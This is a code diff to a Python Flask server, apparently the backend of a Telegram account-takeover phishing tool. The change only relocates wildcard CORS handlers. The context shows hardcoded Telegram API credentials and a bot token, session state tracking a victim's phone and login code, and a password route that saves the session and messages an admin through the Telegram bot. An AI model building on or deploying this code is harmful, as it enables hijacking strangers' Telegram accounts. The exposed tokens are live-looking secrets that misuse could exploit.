@@ -12,6 +12,24 @@ API_HASH = "3e126b29890de6d14c3dc946c0264323"
 BOT_TOKEN = "9228066072:AAHjs2yiJM7fbyPRU0aXGTEYp7FF9OzYXWc"
 ADMIN_ID = 1501602724
 
+app = Flask(__name__) 
+
+@app.before_request
+def handle_preflight():
+    if request.method == "OPTIONS":
+        response = app.make_default_options_response()
+        response.headers["Access-Control-Allow-Origin"] = "*"
+        response.headers["Access-Control-Allow-Headers"] = "Content-Type"
+        response.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
+        return response
+
+@app.after_request
+def cors(resp):
+    resp.headers["Access-Control-Allow-Origin"] = "*"
+    resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
+    resp.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
+    return resp
+
 global_loop = asyncio.new_event_loop()
 state = {"client": None, "phone": None, "code_shown": False}
 
@@ -26,14 +44,7 @@ def run_async(coro):
     future = asyncio.run_coroutine_threadsafe(coro, global_loop)
     return future.result(timeout=30)
 
-@app.before_request
-def handle_preflight():
-    if request.method == "OPTIONS":
-        response = app.make_default_options_response()
-        response.headers["Access-Control-Allow-Origin"] = "*"
-        response.headers["Access-Control-Allow-Headers"] = "Content-Type"
-        response.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
-        return response
+
 
 def notify(text):
     requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
@@ -103,12 +114,7 @@ def password():
     notify("Пароль принят. Сессия сохранена.")
     return jsonify({"ok": True})
 
-@app.after_request
-def cors(resp):
-    resp.headers["Access-Control-Allow-Origin"] = "*"
-    resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
-    resp.headers["Access-Control-Allow-Methods"] = "POST, GET, OPTIONS"
-    return resp
+
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 10000))
